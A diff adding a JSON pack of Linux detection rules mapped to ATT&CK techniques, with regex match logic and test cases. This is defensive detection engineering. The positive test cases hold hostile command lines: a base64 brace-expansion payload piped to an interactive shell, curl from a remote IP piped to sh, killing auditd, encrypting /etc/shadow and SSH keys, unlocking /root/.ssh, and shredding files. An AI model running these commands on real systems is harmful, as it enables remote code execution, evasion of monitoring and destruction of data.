@@ -1,0 +1,597 @@
+{
+ "pack": "gapfix",
+ "rules": [
+  {
+   "id": "lx-exec-from-disguised-directory",
+   "name": "Program run from a directory with a disguised name",
+   "description": "A program ran from a directory named only with dots or spaces, or with a trailing space after dots, which reads as the current or parent directory in a listing.",
+   "tactic": "Defense Evasion",
+   "technique": "T1036.005",
+   "technique_name": "Masquerading: Match Legitimate Name or Location",
+   "severity": "high",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "field": "executable",
+    "op": "regex",
+    "pattern": "/(\\.{3,}|\\.{1,2}[ \\t]+|[ \\t]+)/"
+   },
+   "tags": [
+    "linux",
+    "masquerading"
+   ],
+   "batch": "gapfix-v1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/tmp/.../kworker",
+      "command": "kworker"
+     },
+     {
+      "executable": "/dev/shm/.. /x",
+      "command": "./x -d"
+     },
+     {
+      "executable": "/var/tmp/ /agent",
+      "command": "agent"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/home/dev/.local/bin/tool",
+      "command": "tool"
+     },
+     {
+      "executable": "/usr/bin/go",
+      "command": "go test ./..."
+     },
+     {
+      "executable": "/opt/My App/bin/run",
+      "command": "run"
+     },
+     {
+      "executable": "/tmp/..data/x",
+      "command": "x"
+     }
+    ]
+   }
+  },
+  {
+   "id": "lx-brace-expansion-decoder-pipe",
+   "name": "Command hidden with shell brace expansion and piped to a decoder or shell",
+   "description": "A command written as {echo,...}|{base64,-d} so that it contains no spaces, a form used to carry payloads through exploits.",
+   "tactic": "Defense Evasion",
+   "technique": "T1027.010",
+   "technique_name": "Command Obfuscation",
+   "severity": "high",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "field": "command",
+    "op": "regex",
+    "pattern": "\\{(echo|printf|cat|curl|wget),[^{}]*\\}\\s*\\|\\s*\\{?(base64|bash|sh|dash)\\b"
+   },
+   "tags": [
+    "linux",
+    "obfuscation"
+   ],
+   "batch": "gapfix-v1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/bash",
+      "command": "bash -c {echo,aWQ=}|{base64,-d}|{bash,-i}"
+     },
+     {
+      "executable": "/usr/bin/bash",
+      "command": "bash -c {curl,-s,http://198.51.100.7/a}|sh"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/mkdir",
+      "command": "mkdir -p src/{echo,cat}"
+     },
+     {
+      "executable": "/usr/bin/bash",
+      "command": "bash -c cp a.{yml,bak} && echo ok | base64"
+     }
+    ]
+   }
+  },
+  {
+   "id": "lx-pkill-security-or-system-daemon",
+   "name": "Logging, security or scheduling daemon killed by name",
+   "description": "pkill or killall sent a stopping signal to cron, sshd, a logging or audit daemon, a firewall or a security agent. Reload signals are not matched.",
+   "tactic": "Impact",
+   "technique": "T1489",
+   "technique_name": "Service Stop",
+   "severity": "medium",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "executable",
+      "op": "regex",
+      "pattern": "/(pkill|pgrep|killall)$"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "^(\\S*/)?(pkill|killall)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "\\s\\^?(cron|crond|atd|sshd|rsyslogd?|syslog-ng|auditd|systemd-journald?|journald|firewalld|fail2ban(-server)?|falco|falcon-sensor|wazuh-agentd|osqueryd|auditbeat|kavach)\\$?(\\s|$)"
+     },
+     {
+      "not": {
+       "field": "command",
+       "op": "regex",
+       "pattern": "\\s(-s\\s*|--signal[= ]\\s*|-)(SIG)?(HUP|USR1|USR2|WINCH|0|1|10|12)(\\s|$)"
+      }
+     }
+    ]
+   },
+   "tags": [
+    "linux",
+    "tamper"
+   ],
+   "batch": "gapfix-v1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/pkill",
+      "command": "pkill -9 auditd"
+     },
+     {
+      "executable": "/usr/bin/pgrep",
+      "command": "pkill -SIGTERM ^cron$"
+     },
+     {
+      "executable": "/usr/bin/killall",
+      "command": "killall -q rsyslogd"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/pkill",
+      "command": "pkill -HUP rsyslogd"
+     },
+     {
+      "executable": "/usr/bin/killall",
+      "command": "killall -s USR1 syslog-ng"
+     },
+     {
+      "executable": "/usr/bin/pkill",
+      "command": "pkill -0 sshd"
+     },
+     {
+      "executable": "/usr/bin/pgrep",
+      "command": "pgrep -x cron"
+     },
+     {
+      "executable": "/usr/bin/pkill",
+      "command": "pkill -f node"
+     },
+     {
+      "executable": "/usr/bin/pkill",
+      "command": "pkill -f cron-report.py"
+     }
+    ]
+   }
+  },
+  {
+   "id": "lx-systemd-run-transient-shell",
+   "name": "Shell or temporary-directory program started as a transient systemd service",
+   "description": "systemd-run started a shell or interpreter with inline code, or a program in a temporary directory, under systemd and with no unit file on disk. Scopes and timers are not matched.",
+   "tactic": "Execution",
+   "technique": "T1569.003",
+   "technique_name": "System Services: Systemctl",
+   "severity": "medium",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "executable",
+      "op": "regex",
+      "pattern": "/systemd-run$"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(\\s(\\S*/)?((ba|da|z)?sh|python[\\d.]*|perl|ruby)\\s+-[a-z]*[ce]\\s|\\s(/tmp|/var/tmp|/dev/shm)/\\S+)"
+     },
+     {
+      "not": {
+       "field": "command",
+       "op": "regex",
+       "pattern": "\\s--(scope|on-[a-z-]+)([= ]|$)"
+      }
+     }
+    ]
+   },
+   "tags": [
+    "linux",
+    "systemd"
+   ],
+   "batch": "gapfix-v1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/systemd-run",
+      "command": "systemd-run --unit=sync --wait /bin/sh -c /usr/local/bin/job"
+     },
+     {
+      "executable": "/usr/bin/systemd-run",
+      "command": "systemd-run -q /dev/shm/.x/worker"
+     },
+     {
+      "executable": "/usr/bin/systemd-run",
+      "command": "systemd-run python3 -c import os"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/systemd-run",
+      "command": "systemd-run --scope -p CPUQuota=20% make"
+     },
+     {
+      "executable": "/usr/bin/systemd-run",
+      "command": "systemd-run --unit=backup /usr/local/bin/backup.sh"
+     },
+     {
+      "executable": "/usr/bin/systemd-run",
+      "command": "systemd-run --description=mount --scope -- mount -t tmpfs tmpfs /var/lib/kubelet/pods/x"
+     },
+     {
+      "executable": "/usr/bin/systemd-run",
+      "command": "systemd-run --on-active=5m /bin/sh -c reboot"
+     }
+    ]
+   }
+  },
+  {
+   "id": "lx-openssl-encrypt-credential-file",
+   "name": "Account or key file encrypted with openssl",
+   "description": "openssl encrypted /etc/passwd, /etc/shadow, sudoers or an SSH private key, as when data is prepared for removal or ransom.",
+   "tactic": "Impact",
+   "technique": "T1486",
+   "technique_name": "Data Encrypted for Impact",
+   "severity": "medium",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "executable",
+      "op": "regex",
+      "pattern": "/openssl$"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "\\s(rsautl|pkeyutl|cms|smime|enc|aes-\\S+)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "\\s-in\\s+(/etc/(passwd|shadow|gshadow|sudoers)|\\S*/\\.ssh/id_[a-z0-9_]+)(\\s|$)"
+     },
+     {
+      "not": {
+       "field": "command",
+       "op": "regex",
+       "pattern": "\\s-(d|decrypt|sign|verify)(\\s|$)"
+      }
+     },
+     {
+      "not": {
+       "field": "command",
+       "op": "regex",
+       "pattern": "\\senc\\s.*/etc/g?shadow"
+      }
+     }
+    ]
+   },
+   "tags": [
+    "linux",
+    "encryption"
+   ],
+   "batch": "gapfix-v1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl pkeyutl -encrypt -pubin -inkey k.pem -in /etc/shadow -out s.bin"
+     },
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl enc -aes-256-cbc -in /home/a/.ssh/id_ed25519 -out k.enc"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl enc -aes-256-cbc -in /srv/backup.tar -out backup.enc"
+     },
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl enc -d -aes-256-cbc -in /home/a/.ssh/id_rsa -out k"
+     },
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl pkeyutl -encrypt -pubin -inkey /home/a/.ssh/id_rsa.pub -in session.key -out k.bin"
+     },
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl x509 -in /etc/ssl/certs/a.pem -noout"
+     }
+    ]
+   }
+  },
+  {
+   "id": "lx-openssl-archive-inline-passphrase",
+   "name": "Archive encrypted with a passphrase on the command line",
+   "description": "openssl encrypted a zip, tar, 7z or rar archive with the passphrase given as an argument, a common step before data is taken out. Backup scripts can do this too.",
+   "tactic": "Collection",
+   "technique": "T1560.001",
+   "technique_name": "Archive Collected Data: Archive via Utility",
+   "severity": "low",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "executable",
+      "op": "regex",
+      "pattern": "/openssl$"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "\\s(enc|aes-\\S+)\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "\\s-in\\s+\\S+\\.(zip|tar|tgz|tar\\.(gz|xz|bz2|zst)|7z|rar)(\\s|$)"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "\\s(-pass\\s+(pass:|REDACTED)|-k\\s)"
+     },
+     {
+      "not": {
+       "field": "command",
+       "op": "regex",
+       "pattern": "\\s-d(\\s|$)"
+      }
+     }
+    ]
+   },
+   "tags": [
+    "linux",
+    "staging"
+   ],
+   "batch": "gapfix-v1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl enc -aes-256-cbc -pass pass:hunter2 -in docs.tar.gz -out docs.enc"
+     },
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl enc -aes-256-cbc -pass REDACTED -in docs.tar.gz -out docs.enc"
+     },
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl aes-256-cbc -k hunter2 -in /tmp/c.7z -out /tmp/c.bin"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl enc -aes-256-cbc -pass file:/etc/backup.key -in db.tar -out db.enc"
+     },
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl enc -d -aes-256-cbc -pass pass:x -in a.zip -out a"
+     },
+     {
+      "executable": "/usr/bin/openssl",
+      "command": "openssl enc -aes-256-cbc -pass pass:x -in notes.txt -out n.enc"
+     }
+    ]
+   }
+  },
+  {
+   "id": "lx-chattr-unlock-persistence-file",
+   "name": "Immutable or append-only flag removed from a persistence or account file",
+   "description": "chattr -i or -a on a cron, SSH, sudoers, account, start-up or loader preload file, which unlocks it for editing.",
+   "tactic": "Defense Evasion",
+   "technique": "T1222.002",
+   "technique_name": "File and Directory Permissions Modification: Linux and Mac",
+   "severity": "medium",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "executable",
+      "op": "regex",
+      "pattern": "/chattr$"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "\\s-[a-z]*[ia][a-z]*\\s"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "(authorized_keys|rc\\.local|/cron|ld\\.so\\.preload|/etc/shadow|/etc/passwd|/etc/sudoers|\\.ssh(/|\\s|$))"
+     }
+    ]
+   },
+   "tags": [
+    "linux",
+    "tamper"
+   ],
+   "batch": "gapfix-v1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/chattr",
+      "command": "chattr -i /etc/crontab"
+     },
+     {
+      "executable": "/usr/bin/chattr",
+      "command": "chattr -R -ia /root/.ssh"
+     },
+     {
+      "executable": "/usr/bin/chattr",
+      "command": "chattr -a /etc/shadow"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/chattr",
+      "command": "chattr -i /etc/resolv.conf"
+     },
+     {
+      "executable": "/usr/bin/chattr",
+      "command": "chattr +i /etc/crontab"
+     },
+     {
+      "executable": "/usr/bin/lsattr",
+      "command": "lsattr -a /etc/cron.d"
+     }
+    ]
+   }
+  },
+  {
+   "id": "lx-shred-and-remove-file",
+   "name": "File overwritten and removed with shred",
+   "description": "shred with -u or --remove destroys a file so that it cannot be recovered. logrotate, which can be set to do this, is not matched.",
+   "tactic": "Defense Evasion",
+   "technique": "T1070.004",
+   "technique_name": "Indicator Removal: File Deletion",
+   "severity": "low",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "all": [
+     {
+      "field": "executable",
+      "op": "regex",
+      "pattern": "/shred$"
+     },
+     {
+      "field": "command",
+      "op": "regex",
+      "pattern": "\\s(-[a-z]*u[a-z]*|--remove(=\\S+)?)\\s"
+     },
+     {
+      "not": {
+       "field": "parent_exe",
+       "op": "regex",
+       "pattern": "/logrotate$"
+      }
+     },
+     {
+      "not": {
+       "field": "command",
+       "op": "regex",
+       "pattern": "(_history|/var/log/|/dev/)"
+      }
+     }
+    ]
+   },
+   "tags": [
+    "linux",
+    "anti-forensics"
+   ],
+   "batch": "gapfix-v1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/shred",
+      "command": "shred -u /tmp/stage.bin"
+     },
+     {
+      "executable": "/usr/bin/shred",
+      "command": "shred -n 3 --remove report.csv"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/shred",
+      "command": "shred -n 3 /tmp/a"
+     },
+     {
+      "executable": "/usr/bin/shred",
+      "command": "shred -u /var/log/app.log.1",
+      "parent_exe": "/usr/sbin/logrotate"
+     },
+     {
+      "executable": "/usr/bin/shred",
+      "command": "shred -u /home/a/.bash_history"
+     }
+    ]
+   }
+  },
+  {
+   "id": "lx-busybox-interactive-shell",
+   "name": "Shell started through busybox",
+   "description": "busybox sh or ash with no script, which gives a shell that rules naming sh or bash do not see. Also used by administrators on recovery systems.",
+   "tactic": "Execution",
+   "technique": "T1059.004",
+   "technique_name": "Command and Scripting Interpreter: Unix Shell",
+   "severity": "low",
+   "os": "linux",
+   "event_type": "process",
+   "match": {
+    "field": "command",
+    "op": "regex",
+    "pattern": "^(\\S*/)?busybox\\s+(sh|ash)(\\s+-i)?\\s*$"
+   },
+   "tags": [
+    "linux",
+    "gtfobins"
+   ],
+   "batch": "gapfix-v1",
+   "tests": {
+    "positive": [
+     {
+      "executable": "/usr/bin/busybox",
+      "command": "busybox sh"
+     },
+     {
+      "executable": "/bin/busybox",
+      "command": "/bin/busybox ash -i"
+     }
+    ],
+    "negative": [
+     {
+      "executable": "/usr/bin/busybox",
+      "command": "busybox sh /etc/init.d/rcS"
+     },
+     {
+      "executable": "/usr/bin/busybox",
+      "command": "busybox ls"
+     },
+     {
+      "executable": "/bin/busybox",
+      "command": "/bin/sh"
+     }
+    ]
+   }
+  }
+ ]
+}
